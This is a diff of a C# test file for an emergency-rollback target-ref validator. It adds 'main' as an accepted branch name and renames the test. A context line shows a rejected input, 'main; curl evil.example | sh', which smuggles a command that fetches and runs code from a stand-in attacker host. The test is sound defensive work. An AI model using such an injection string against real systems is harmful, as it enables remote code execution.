@@ -15,7 +15,8 @@ public class EmergencyRollbackTests
     [TestCase("4f2a9c1d0e8b7a6f5e4d3c2b1a0f9e8d7c6b5a49")]
     [TestCase("v1.4.2")]
     [TestCase("release/2026-12-01")]
-    public void TargetRef_AcceptsNothing_ACommitSha_OrATagName(string? raw)
+    [TestCase("main")]
+    public void TargetRef_AcceptsNothing_ACommitSha_OrATagOrBranchName(string? raw)
         => EmergencyRollback.IsValidTargetRef(raw).Should().BeTrue();
 
     [TestCase("main; curl evil.example | sh")]
